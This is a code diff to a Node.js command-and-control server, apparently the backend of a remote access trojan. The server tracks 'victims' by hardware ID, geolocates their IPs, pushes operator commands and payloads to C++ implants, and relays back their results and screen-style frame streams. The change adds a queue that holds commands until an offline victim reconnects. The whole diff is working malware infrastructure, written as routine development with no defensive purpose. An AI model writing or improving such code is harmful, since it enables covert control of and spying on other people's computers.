@@ -11,8 +11,8 @@ app.use(express.json({ limit: '50mb' }));
 
 let clients = [];
 let watchers = new Map();
+let pendingCommands = []; // очередь команд для клиентов, которые ещё не подключились по WS
 
-// --- Геолокация по публичному IP ---
 async function lookupCountry(ip) {
     if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') ||
         ip.startsWith('192.168.') || ip.startsWith('10.') || ip.startsWith('172.')) {
@@ -27,7 +27,6 @@ async function lookupCountry(ip) {
     } catch { return { country: 'N/A', code: '' }; }
 }
 
-// --- Регистрация / пинг ---
 app.post('/api/register', async (req, res) => {
     const b = req.body || {};
     const hwid = b.hwid || b.uid;
@@ -64,7 +63,6 @@ app.post('/api/register', async (req, res) => {
     res.json({ ok: true });
 });
 
-// --- Список клиентов для сайта ---
 app.get('/api/victims', (req, res) => {
     res.json(clients.map(c => ({
         hwid: c.hwid,
@@ -78,7 +76,6 @@ app.get('/api/victims', (req, res) => {
     })));
 });
 
-// --- Оффлайн через 2 секунды без пинга ---
 setInterval(() => {
     const now = Date.now();
     clients.forEach(c => {
@@ -87,7 +84,6 @@ setInterval(() => {
     });
 }, 1000);
 
-// --- WebSocket: клиенты (C++) и зрители (браузер) ---
 wss.on('connection', (ws) => {
     ws.role = 'viewer';
     ws.hwid = null;
@@ -102,6 +98,15 @@ wss.on('connection', (ws) => {
             const c = clients.find(x => x.hwid === ws.hwid);
             if (c) { c.ws = ws; c.status = 'online'; c.lastSeen = Date.now(); }
             ws.send(JSON.stringify({ type: 'registered', hwid: ws.hwid }));
+
+            // Отправить клиенту накопившиеся команды
+            pendingCommands = pendingCommands.filter(pc => {
+                if (pc.hwid === ws.hwid) {
+                    ws.send(JSON.stringify({ type: 'command', id: pc.id, cmd: pc.cmd, payload: pc.payload }));
+                    return false;
+                }
+                return true;
+            });
             return;
         }
 
@@ -125,44 +130,30 @@ wss.on('connection', (ws) => {
             return;
         }
 
-        // Команда от браузера к клиенту
         if (ws.role === 'viewer' && msg.type === 'command') {
             const c = clients.find(x => x.hwid === msg.hwid);
-            if (c && c.ws) {
-                c.ws.send(JSON.stringify({
-                    type: 'command',
-                    id: msg.id,
-                    cmd: msg.cmd,
-                    payload: msg.payload
-                }));
+            const cmdObj = { type: 'command', id: msg.id, cmd: msg.cmd, payload: msg.payload };
+            if (c && c.ws && c.ws.readyState === 1) {
+                c.ws.send(JSON.stringify(cmdObj));
+            } else {
+                pendingCommands.push({ hwid: msg.hwid, id: msg.id, cmd: msg.cmd, payload: msg.payload });
             }
             return;
         }
 
-        // Результат от клиента
         if (ws.role === 'client' && msg.type === 'result') {
             const set = watchers.get(ws.hwid);
             if (set) {
-                const out = JSON.stringify({
-                    type: 'result',
-                    id: msg.id,
-                    cmd: msg.cmd,
-                    data: msg.data
-                });
+                const out = JSON.stringify({ type: 'result', id: msg.id, cmd: msg.cmd, data: msg.data });
                 set.forEach(v => { if (v.readyState === 1) v.send(out); });
             }
             return;
         }
 
-        // Кадр от клиента
         if (ws.role === 'client' && msg.type === 'frame') {
             const set = watchers.get(ws.hwid);
             if (set) {
-                const out = JSON.stringify({
-                    type: 'frame',
-                    stream: msg.stream,
-                    data: msg.data
-                });
+                const out = JSON.stringify({ type: 'frame', stream: msg.stream, data: msg.data });
                 set.forEach(v => { if (v.readyState === 1) v.send(out); });
             }
             return;
